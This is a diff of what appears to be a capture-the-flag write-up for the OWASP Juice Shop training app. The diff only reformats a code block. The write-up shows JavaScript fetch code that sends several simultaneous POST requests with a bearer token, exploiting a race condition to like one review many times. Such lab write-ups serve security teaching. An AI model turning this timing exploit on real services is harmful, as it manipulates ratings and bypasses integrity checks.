@@ -8,7 +8,8 @@
   .then(r => r.json())
   .then(d => console.log(d.data[0]._id))`
 4. Craft multiple POST requests to like the same review:
-   `const reviewId = 'uanAWfA8HMzFWLy7b'
+```
+  const reviewId = 'uanAWfA8HMzFWLy7b'
 
 fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
   method: 'POST',
@@ -35,7 +36,8 @@ fetch('https://ctf.juice.cyber.epitest.eu/rest/products/reviews', {
     'Authorization': `Bearer ${localStorage.getItem('token')}`
   },
   body: JSON.stringify({ id: reviewId })
-})`
+})
+```
 5. Execute all requests simultaneously to exploit the timing window
 6. Multiple likes are registered for the same review
 
